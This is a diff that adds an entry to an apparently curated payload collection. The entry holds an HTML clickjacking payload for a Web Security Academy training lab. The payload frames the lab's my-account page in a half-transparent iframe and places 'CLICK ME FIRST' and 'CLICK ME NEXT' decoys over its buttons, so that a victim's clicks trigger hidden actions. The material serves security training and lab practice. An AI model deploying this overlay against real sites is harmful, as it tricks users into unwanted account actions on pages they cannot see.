@@ -1,0 +1,19 @@
+id: wsa/clickjacking/lab-05/clickjacking-lab-05.html
+title: clickjacking-lab-05.html
+category: Payloads
+tool: null
+vuln_class: Clickjacking
+tags:
+- wsa
+- clickjacking
+- html
+source_repo: Web-Security-Academy-Series
+source_path: clickjacking/lab-05/clickjacking-lab-05.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/clickjacking/lab-05/clickjacking-lab-05.html
+source_license: GPL-3.0-or-later
+upstream_hash: 1144cebebdb2e2a0c97e21c79a03aed7259ff84838caeb4122de3d513be9db40
+ingest_hash: 814eb5b0ad177d04167fae0f24f8205a950618e382cb4e9718cd76b8014182a5
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# clickjacking-lab-05.html\n\n```html\n<style>\n    iframe {\n      position:relative;\n      width: 1000px;\n      height: 1000px;\n      opacity: 0.5;\n      z-index: 2;\n  }\n  \n   .firstClick {\n     position: absolute;\n     top: 515px;\n     left: 45px;\n     z-index=1;\n  }\n  \n   .secondClick {\n     position: absolute;\n     top: 310px;\n     left: 200px;\n     z-index: 1;\n  }\n  \n  </style>\n  \n  <div class=\"firstClick\">CLICK ME FIRST</div>\n  <div class=\"secondClick\">CLICK ME NEXT</div>\n  \n  \n  <iframe src=\"https://0aef001e043b95b1c1b43a2300590036.web-security-academy.net/my-account\"></iframe>\n```"
